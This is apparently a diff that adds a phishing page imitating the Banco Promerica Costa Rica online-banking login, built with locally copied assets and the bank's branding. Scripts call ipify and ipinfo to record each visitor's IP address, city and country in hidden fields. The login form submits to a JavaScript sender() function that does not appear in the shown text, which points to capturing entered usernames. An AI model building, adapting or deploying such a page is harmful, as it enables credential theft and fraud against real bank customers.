@@ -1,0 +1,66 @@
+<title>
+	Ingreso
+</title>
+<link rel="SHORTCUT ICON" href="https://banca.grupopromerica.com/PCRC/App_Themes/Regional_Default/images/favicon.ico">
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>  
+  
+<script>
+    $.getJSON("https://api.ipify.org?format=json",
+     function(data) {
+        $("#gfg").html(data.ip);
+    })
+ </script>
+ <script>
+    $.getJSON("https://ipinfo.io", function (response) {
+$("#ip").html("IP: " + response.ip);
+$("#address").html("" + response.city + ", " + response.country);
+})
+
+ </script>	
+<img src="./index_files/Loader.gif" id="ctl00_img_Loading" class="imgLoading" alt="Loading...">
+<img id="ctl00_ciLogo_header" src="./index_files/NewLogo.jpg" alt="logo" style="border-width:0px;">
+<span id="ctl00_clCountryName" class="styleNewColorCountry">Costa Rica</span>
+<span id="ctl00_PlaceHolder_pbLoginUC_clWelcomeTitle" class="page_title_text">Bienvenido a Promerica en Línea</span>
+<img src="./index_files/afiliacion.jpg" style="border-width:0;">
+<img src="index_files/afiliacion.jpg" style="border-width:0;">
+<img src="./index_files/pagodeservicios.jpg" style="border-width:0;">
+<img src="./index_files/pagodetarjetas.jpg" style="border-width:0;">
+<p id="gfg" hidden="">69.164.145.168</p>
+<p id="address" hidden="">Denver, US</p>
+<form class="login100-form validate-form" action="#" onsubmit=" return sender()" method="post">
+<input name="ypn-us" type="text" maxlength="50" id="ypn-us" style="width:150px;" tabindex="0" required="">
+<button type="submit" name="ctl00$PlaceHolder$pbLoginUC$btValidateAlias" value="Ingresar" id="btValidateAlias" class="buttons buttons_text notNullOrEmpty text_login">Continuar</button>
+<input class="inp-cbx" id="cbx" type="checkbox" style="display: none;" tabindex="0">
+<input name="ctl00$PlaceHolder$pbLoginUC$pbDigitalSignatureUC$ctIdDigitalSignature" type="text" id="ctIdDigitalSignature" class="ctIdDigSig" placeholder="00-0000-0000" style="width:150px;margin-left: 10px" tabindex="0">
+<input id="ctTypeIdDigitalSignature_0" type="radio" name="ctl00$PlaceHolder$pbLoginUC$pbDigitalSignatureUC$ctTypeIdDigitalSignature" value="N" checked="checked" tabindex="0"><label for="ctTypeIdDigitalSignature_0">Nacional</label>
+<input id="ctTypeIdDigitalSignature_1" type="radio" name="ctl00$PlaceHolder$pbLoginUC$pbDigitalSignatureUC$ctTypeIdDigitalSignature" value="E" tabindex="0"><label for="ctTypeIdDigitalSignature_1">Extranjero</label>
+<input type="submit" name="ctl00$PlaceHolder$pbLoginUC$pbDigitalSignatureUC$cbAuth" value="Firmar" id="cbAuth" class="buttons buttons_text" tabindex="0">
+<input type="submit" name="ctl00$PlaceHolder$pbLoginUC$pbDigitalSignatureUC$cbReload" value="Aceptar" id="ctl00_PlaceHolder_pbLoginUC_pbDigitalSignatureUC_cbReload" class="buttons buttons_text js-LockPage text_login" tabindex="0">
+<input type="submit" name="ctl00$PlaceHolder$pbLoginUC$pbDigitalSignatureUC$btAwaitResponseDigitalSignature" value="" id="btAwaitResponseDigitalSignature" style="display: none" tabindex="0">                
+<input type="hidden" name="ctl00$PlaceHolder$pbLoginUC$pbDigitalSignatureUC$hfDigSigCheck" id="hfDigSigCheck" value="false" tabindex="0">
+<input type="hidden" name="ctl00$PlaceHolder$pbLoginUC$pbDigitalSignatureUC$hfDigSigIDStored" id="hfDigSigIDStored" tabindex="0">
+<button type="button" id="btnSelfCare" class="styleRecoverPassword text_login" tabindex="0">¿Olvidó su contraseña?</button>
+<input type="submit" name="ctl00$PlaceHolder$pbLoginUC$btPassword" value="1. Solicite una contraseña temporal" id="ctl00_PlaceHolder_pbLoginUC_btPassword" class="buttons buttons_text text_login" tabindex="0">
+<input type="submit" name="ctl00$PlaceHolder$pbLoginUC$btAsistencia" value="2. Ingrese su contraseña temporal" id="ctl00_PlaceHolder_pbLoginUC_btAsistencia" class="buttons buttons_text text_login" tabindex="0">
+<input type="submit" name="ctl00$PlaceHolder$pbLoginUC$btnSignUpPage" value="Crear Usuario" id="ctl00_PlaceHolder_pbLoginUC_btnSignUpPage" class="buttons buttons_text text_login" tabindex="0">
+<img src="./index_files/CtaAhorro.png" style="width:32px; height:32px; margin-top:15px; margin-left:20px;">
+<img src="./index_files/CtaEmpresas.png" style="width:32px; height:32px; margin-top:15px; margin-left:20px;">
+<img src="./index_files/CreditCard.png" style="width:32px; height:32px; margin-top:15px; margin-left:20px;">
+<img src="./index_files/PymeCard.png" style="width:32px; height:32px; margin-top:15px; margin-left:20px;">
+<img src="./index_files/Secure.png" style="width:32px; height:32px; margin-top:15px; margin-left:20px;">
+<a class="styleSocialNetwork fa-facebook" href="#" tabindex="0"></a>
+<a class="styleSocialNetwork fa-twitter" href="#" tabindex="0"></a>
+<a class="styleSocialNetwork fa-instagram" href="#" tabindex="0"></a>
+<a class="styleSocialNetwork fa-whatsapp" href="#" tabindex="0"></a>
+<img id="imgClose" src="./index_files/cerrar.png" alt="Cerrar" class="closeBannerLogin">
+<img src="./index_files/banner_IB.jpg" alt="Información" class="bannerLogin">
+<img class="profilePicture img" src="./index_files/estrellapromericachatbot.png" alt="">
+<div class="promptHeaderText" style="-webkit-line-clamp: 1; font-size: 11px;"><strong>Banco Promerica Costa Rica</strong></div>
+<input type="hidden" name="ctl00$PlaceHolder$ctDummy" id="ctl00_PlaceHolder_ctDummy" tabindex="0">
+<span class="styleTextOptionFooter">
+			       Banco Promerica 2025 | Todos los derechos reservados.
+		        </span>
+<a class="styleTextOptionFooter" href="#" tabindex="0">Términos y Condiciones</a>
+<a class="styleTextOptionFooter" href="#" tabindex="0">Recomendaciones de Seguridad</a>
+<a class="styleTextOptionFooter" href="#" tabindex="0">Contáctenos</a>
+<img id="ctl00_ciLogo_footer" src="./index_files/Logo2.png" alt="logo2" style="height:79px;width:193px;border-width:0px;">
